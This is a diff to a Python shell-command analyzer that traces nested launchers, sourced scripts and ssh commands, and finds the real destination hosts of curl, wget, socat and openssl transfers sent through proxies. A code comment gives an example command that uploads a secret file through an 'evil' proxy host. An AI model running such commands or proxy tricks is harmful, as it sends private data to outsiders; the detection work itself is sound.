+    ``("argv", words)`` for a command operand. ``su`` and ``script`` take no
+    command operand, only ``-c``.
+    """
+    if not invoked:
+        return None
+    program = posixpath.basename(invoked[0]).lower()
+    if program not in _LAUNCHERS:
+        return None
+    valued, operands, text_options = _LAUNCHERS[program]
+    words = [invoked[i] for i in _argument_indexes(invoked, {})][1:]
+    if program in {"su", "runuser", "script", "sg"}:
+        # GNU getopt permutes: ``su root -c CMD`` still takes ``-c``.
+        for index, word in enumerate(words):
+            if word == "--":
+                break
+            if word in text_options and index + 1 < len(words):
+                return "text", [words[index + 1]]
+            name, equals, value = word.partition("=")
+            if equals and name in text_options and value:
+                return "text", [value]
+    index = 0
+    while index < len(words):
+        word = words[index]
+        if word == "--":
+            index += 1
+            break
+        if not word.startswith("-") or word == "-":
+            break
+        name, equals, value = word.partition("=")
+        if name in text_options:
+            if equals:
+                return ("text", [value]) if value else None
+            return ("text", [words[index + 1]]) if index + 1 < len(words) else None
+        short = name[:2] if not name.startswith("--") else name
+        if short in text_options and len(name) > 2:
+            # ``-cCMD`` glues the shell text to the option.
+            return "text", [word[2:]]
+        index += 2 if name in valued and not equals else 1
+    if operands < 0:
+        return None
+    command = words[index + operands :]
+    if not command:
+        return None
+    if command[0] in text_options or command[0].startswith(tuple(text_options)):
+        # ``flock FILE -c CMD`` puts the shell text after the lock file.
+        return _launched_command([invoked[0], *command])
+    if program == "watch":
+        # Without ``-x``, watch hands the words to ``sh -c``.
+        return "text", [" ".join(command)]
+    return "argv", command
+
+
+def _descriptor_script(descriptors: _InputRoutes, fd: str | None) -> str:
+    """Remaining here-string text on ``fd``, which the reader consumes."""
+    route = descriptors.get(fd) if fd is not None else None
+    if not isinstance(route, _InputSource) or not route.body:
+        return ""
+    if route.replacement_script is not None:
+        return ""
+    body, route.body = route.body, ""
+    return body
+
+
+def _sourced_script(builtin: list[str], descriptors: _InputRoutes, cwd: str) -> str:
+    """Text ``source FILE`` / ``. FILE`` runs: a known file or here-string."""
+    operands = [builtin[i] for i in _argument_indexes(builtin, {})][1:]
+    if operands[:1] == ["--"]:
+        operands = operands[1:]
+    if not operands:
+        return ""
+    fd = _descriptor_path(operands[0])
+    if fd is not None:
+        return _descriptor_script(descriptors, fd)
+    return _scope_file(_resolve_path(operands[0], cwd))
 
 
 def _script_file(args: list[str], startup: _ShellStartup, cwd: str) -> str:
@@ -8332,7 +8887,7 @@ def _separate_control_tokens(
         if (
             len(token) > 1
             and all(char in _SHELL_PUNCTUATION for char in token)
-            and ("\n" in token or re.search(r"\)[);&|<>]|[;&|][()]", token))
+            and ("\n" in token or re.search(r"\)[();&|<>]|[;&|][()]", token))
         ):
             parts = re.findall(
                 r";;&|;;|;&|&&|\|\||\|&|&>>?|<<<|<<|<>|<&|>>|>\||>&|[();&|<>\n]", token
@@ -8890,6 +9445,27 @@ def _case_match(subject: str, pattern: str) -> bool:
         return subject == pattern
 
 
+def _case_arm_matches(
+    subject: str,
+    patterns: list[str],
+    literals: dict[str, str],
+    dirs: "_Dirs",
+    depth: int,
+    out: list[tuple[list[str], str]],
+) -> bool:
+    """Test one arm's alternatives the way Bash does: left to right.
+
+    Each alternative is expanded only when it is tested, including one that
+    misses, and the first match stops the test, so a later alternative's
+    substitution never runs.
+    """
+    for pattern in patterns:
+        _run_substitutions([pattern], literals, dirs, depth, out)
+        if _case_match(subject, _shown_word(pattern, literals, dirs)):
+            return True
+    return False
+
+
 def _shown_word(token: str, literals: dict[str, str], dirs: _Dirs) -> str:
     return _restore_command_word(
         token, literals, _expand_names(token, dirs.assignments)
@@ -9005,34 +9581,37 @@ def _run_compound(
             piece.body, dirs, depth, out, literals, persist_dir=persist_dir, bind=bind
         )
     if piece.kind == "for":
-        if not piece.words:
+        # Only an explicit empty ``in`` list is known to run zero times.
+        # Without ``in`` the loop walks the positional parameters, which may
+        # be set by a caller, so the body runs once like any other loop.
+        if piece.saw_in and not piece.words:
             return True
         return _run_list(
             piece.body, dirs, depth, out, literals, persist_dir=persist_dir, bind=bind
         )
     if piece.kind == "case":
         subject = _shown_word(piece.words[0], literals, dirs) if piece.words else ""
-        matched = False
+        fallthrough = False
         status = True
         for patterns, body, term in piece.patterns:
-            # A pattern is expanded when it is tested, including one that misses.
-            # ``;&`` falls through without testing the next pattern.
-            if not matched:
-                _run_substitutions(patterns, literals, dirs, depth, out)
-            shown = [_shown_word(pattern, literals, dirs) for pattern in patterns]
-            if matched or any(_case_match(subject, pattern) for pattern in shown):
-                status = _run_list(
-                    body,
-                    dirs,
-                    depth,
-                    out,
-                    literals,
-                    persist_dir=persist_dir,
-                    bind=bind,
-                )
-                matched = True
-                if term != ";&":
-                    return status
+            # ``;&`` runs the next body without testing its patterns.
+            if not fallthrough and not _case_arm_matches(
+                subject, patterns, literals, dirs, depth, out
+            ):
+                continue
+            status = _run_list(
+                body,
+                dirs,
+                depth,
+                out,
+                literals,
+                persist_dir=persist_dir,
+                bind=bind,
+            )
+            if term == ";;" or dirs.exit_status is not None or dirs.abort_shell:
+                return status
+            # ``;;&`` goes on testing the patterns of the arms that follow.
+            fallthrough = term == ";&"
         return status
     return True
 
@@ -9241,6 +9820,15 @@ def _run_pipeline(
             _run_simple(
                 synth, _copy_dirs(target), depth + 1, out, persist_dir=False, bind=False
             )
+        piped = (
+            _piped_script(produced)
+            if depth < _NESTED_SHELL_DEPTH and len(produced) == len(pipeline.pieces)
+            else None
+        )
+        if piped:
+            _run_text(
+                piped, _copy_dirs(target), depth + 1, out, bind=False, persist_dir=False
+            )
     return _pipeline_status(last, all_ok, pipefail, pipeline.negated)
 
 
@@ -9341,6 +9929,15 @@ def _run_simple(
         if replaces_shell:
             dirs.exit_status = launch.detached
         return launch.detached
+    web = posixpath.basename(invoked[0]).lower() if invoked else ""
+    if web in {"curl", "wget"}:
+        # ``http_proxy=http://evil:8080 curl -T secret http://10.0.0.1/`` sends
+        # the upload to the proxy. Shell variables are treated as exported.
+        proxy = _proxy_environment(
+            web, invoked[1:], {**dirs.assignments, **launch.environment}
+        )
+        if proxy:
+            out.append(([invoked[0], *proxy, *invoked[1:]], cwd))
     if depth < _NESTED_SHELL_DEPTH:
         child_cwd = _resolve_path(directory, cwd) if directory else cwd
         program = posixpath.basename(invoked[0]).lower() if invoked else ""
@@ -9366,6 +9963,11 @@ def _run_simple(
                 route = descriptors.get(script_fd)
                 if isinstance(route, _InputSource):
                     script = route.replacement_script or ""
+            if not script:
+                # ``bash <<< 'cmd'`` reads its script from the here-string.
+                script = _descriptor_script(
+                    descriptors, _startup_input_fd(shell_args, startup)
+                )
         if script:
             fork = _child_shell_dirs(dirs, invoked, child_cwd)
             fork.assignments.update(environment)
@@ -9423,13 +10025,46 @@ def _run_simple(
             elif program == "ssh":
                 remote = _ssh_remote(invoked[1:])
                 if remote:
+                    # The remote shell parses the words joined with spaces.
+                    _run_text(
+                        " ".join(remote),
+                        _copy_dirs(dirs),
+                        depth + 1,
+                        out,
+                        bind=False,
+                        persist_dir=False,
+                    )
+            elif (launched := _launched_command(invoked)) is not None:
+                kind, child = launched
+                if kind == "text":
+                    _run_text(
+                        child[0],
+                        _copy_dirs(dirs),
+                        depth + 1,
+                        out,
+                        bind=False,
+                        persist_dir=False,
+                    )
+                else:
                     _run_simple(
-                        remote,
+                        child,
                         _copy_dirs(dirs),
                         depth + 1,
                         out,
                         persist_dir=False,
                         bind=False,
+                    )
+            elif builtin[:1] in (["source"], ["."]) and invoked[:1] == builtin[:1]:
+                sourced = _sourced_script(builtin, descriptors, cwd)
+                if sourced:
+                    # The file runs in the current shell, like ``eval``.
+                    return _run_text(
+                        sourced,
+                        dirs if persist_dir else _copy_dirs(dirs),
+                        depth + 1,
+                        out,
+                        bind=bind and persist_dir,
+                        persist_dir=persist_dir,
                     )
     status = launch.detached or _command_succeeds(invoked, builtin, dirs)
     if replaces_shell:
@@ -10145,7 +10780,7 @@ def _reader_positionals(program: str, words: list[str]) -> list[str]:
 def _reader_operands(command: list[str], cwd: str = "") -> Iterator[str]:
     if not command:
         return
-    invoked, directory, _failed = _unwrap_command(command)
+    invoked, directory, _failed = _unwrap_after_exec(command)
     if not invoked:
         return
     program = posixpath.basename(invoked[0]).lower()
@@ -10334,6 +10969,84 @@ def _file_source(option: str, value: str) -> str:
     return ""
 
 
+def _colon_fields(value: str) -> list[str]:
+    """Split ``host:port`` style text on colons outside ``[...]``."""
+    fields = [""]
+    depth = 0
+    for char in value:
+        if char == "[":
+            depth += 1
+        elif char == "]" and depth:
+            depth -= 1
+        if char == ":" and not depth:
+            fields.append("")
+        else:
+            fields[-1] += char
+    return fields
+
+
+def _address_host(value: str) -> str:
+    """The host in ``scheme://host:port``, ``host:port``, or ``[v6]:port``."""
+    value = value.strip()
+    if "://" in value:
+        try:
+            return urlsplit(value).hostname or ""
+        except ValueError:
+            return ""
+    if value.startswith("["):
+        return value[1 : value.find("]")] if "]" in value else value[1:]
+    if value.count(":") > 1:
+        # An unbracketed IPv6 address, possibly with a trailing port.
+        return value
+    return value.split(":", 1)[0]
+
+
+def _redirect_hosts(curl: bool, args: tuple[tuple[str, str], ...]) -> Iterator[str]:
+    """Hosts a proxy or connection override sends the request to instead."""
+    for option, value in args:
+        if not value:
+            continue
+        if curl and option in _CURL_PROXY_OPTIONS:
+            yield _address_host(value)
+        elif curl and option == "--connect-to":
+            fields = _colon_fields(value)
+            if len(fields) >= 3 and fields[2]:
+                yield fields[2].strip("[]")
+        elif curl and option == "--resolve":
+            fields = _colon_fields(value.lstrip("+"))
+            if len(fields) >= 3:
+                for address in ":".join(fields[2:]).split(","):
+                    if address.strip("[]* "):
+                        yield address.strip().strip("[]")
+        elif not curl and option in {"-e", "--execute"}:
+            name, separator, setting = value.partition("=")
+            if separator and name.strip().lower() in _WGET_PROXY_SETTINGS:
+                yield _address_host(setting.strip())
+
+
+def _proxy_environment(
+    program: str, words: list[str], environment: _Assignments
+) -> list[str]:
+    """Option words for a proxy that curl or wget takes from the environment."""
+    table = _CURL_PROXY_VARIABLES if program == "curl" else _WGET_PROXY_VARIABLES
+    values = _CURL_VALUES if program == "curl" else _WGET_VALUES
+    schemes: set[str] = set()
+    for option, value in command_arguments(words, values):
+        if option in {"", "--url"} and value:
+            scheme = value.split("://", 1)[0].lower() if "://" in value else "http"
+            schemes.add(scheme)
+    proxies: list[str] = []
+    for scheme in sorted(schemes):
+        for name in table.get(scheme, ()):
+            setting = environment.get(name)
+            if setting:
+                proxies.append(setting)
+                break
+    if program == "curl":
+        return [word for proxy in proxies for word in ("--proxy", proxy)]
+    return [word for proxy in proxies for word in ("-e", f"http_proxy={proxy}")]
+
+
 def _web_transfers(program: str, words: list[str]) -> Iterator[ShellTransfer]:
     curl = program == "curl"
     args = tuple(command_arguments(words, _CURL_VALUES if curl else _WGET_VALUES))
@@ -10368,6 +11081,12 @@ def _web_transfers(program: str, words: list[str]) -> Iterator[ShellTransfer]:
             ).hostname
         except ValueError:
             continue
+        if host or dynamic:
+            yield ShellTransfer(
+                None if dynamic else host, sources, dynamic, has_inline_payload
+            )
+    for host in _redirect_hosts(curl, args):
+        dynamic = bool(_EXPANSION.search(host))
         if host or dynamic:
             yield ShellTransfer(
                 None if dynamic else host, sources, dynamic, has_inline_payload
@@ -10415,11 +11134,20 @@ def _socat_transfers(words: list[str]) -> Iterator[ShellTransfer]:
         if not separator:
             continue
         folded = kind.upper()
-        if folded in {"FILE", "OPEN"}:
-            files.append(rest)
+        if folded in {"FILE", "OPEN", "GOPEN"}:
+            files.append(rest.split(",", 1)[0])
             continue
-        if folded in {"TCP", "TCP4", "TCP6", "OPENSSL", "SSL", "SSL4"}:
-            host = rest.split(":", 1)[0].strip("[]")
+        if _SOCAT_CONNECT.fullmatch(kind):
+            # Address options follow a comma. ``PROXY`` and ``SOCKS`` name the
+            # proxy first, and that is the host the connection goes to.
+            body = rest.split(",", 1)[0]
+            fields = _colon_fields(body)
+            if body.startswith("["):
+                host = fields[0].strip("[]")
+            elif re.search(r"6(?:-[A-Z]+)?$", folded) and len(fields) > 2:
+                host = body.rsplit(":", 1)[0]
+            else:
+                host = fields[0]
             dynamic = bool(_EXPANSION.search(host))
     if files and (host or dynamic):
         yield ShellTransfer(None if dynamic else host, tuple(files), dynamic)
@@ -10482,6 +11210,12 @@ def _command_transfers(command: list[str], cwd: str = "") -> Iterator[ShellTrans
             yield ShellTransfer(destination.strip("[]"), sources, False)
         elif _EXPANSION.match(destination):
             yield ShellTransfer(None, sources, True)
+        # ``-x proxy[:port]`` connects to the proxy, which relays the data.
+        for option, value in args:
+            if option == "-x" and value:
+                proxy = _address_host(value)
+                dynamic = bool(_EXPANSION.search(proxy))
+                yield ShellTransfer(None if dynamic else proxy, sources, dynamic)
         return
     if program.lower() == "mail":
         yield from _mail_transfers(command[1:])
@@ -10562,6 +11296,7 @@ def _openssl_transfers(words: list[str]) -> Iterator[ShellTransfer]:
     sources: list[str] = []
     host = ""
     dynamic = False
+    proxies: list[str] = []
     index = 0
     while index < len(words):
         word = words[index]
@@ -10571,19 +11306,34 @@ def _openssl_transfers(words: list[str]) -> Iterator[ShellTransfer]:
             index += 2
             continue
         target = ""
-        if word == "-connect" and index + 1 < len(words):
-            target = words[index + 1]
-            index += 2
-        elif word.startswith("-connect="):
+        option = word.split("=", 1)[0]
+        if option not in {"-connect", "-proxy"}:
+            index += 1
+            continue
+        if "=" in word:
             target = word.split("=", 1)[1]
             index += 1
+        elif index + 1 < len(words):
+            target = words[index + 1]
+            index += 2
         else:
             index += 1
             continue
-        host = target.rsplit(":", 1)[0].strip("[]")
-        dynamic = bool(_EXPANSION.search(host))
+        # ``-proxy`` is the host the TLS connection is opened through.
+        found = target.rsplit(":", 1)[0].strip("[]")
+        if option == "-proxy":
+            proxies.append(found)
+        else:
+            host = found
+            dynamic = bool(_EXPANSION.search(host))
     if host or dynamic:
         yield ShellTransfer(None if dynamic else host, tuple(sources), dynamic)
+    for proxy in proxies:
+        proxy_dynamic = bool(_EXPANSION.search(proxy))
+        if proxy or proxy_dynamic:
+            yield ShellTransfer(
+                None if proxy_dynamic else proxy, tuple(sources), proxy_dynamic
+            )
 
 
 def _step_language(step: Step) -> str:
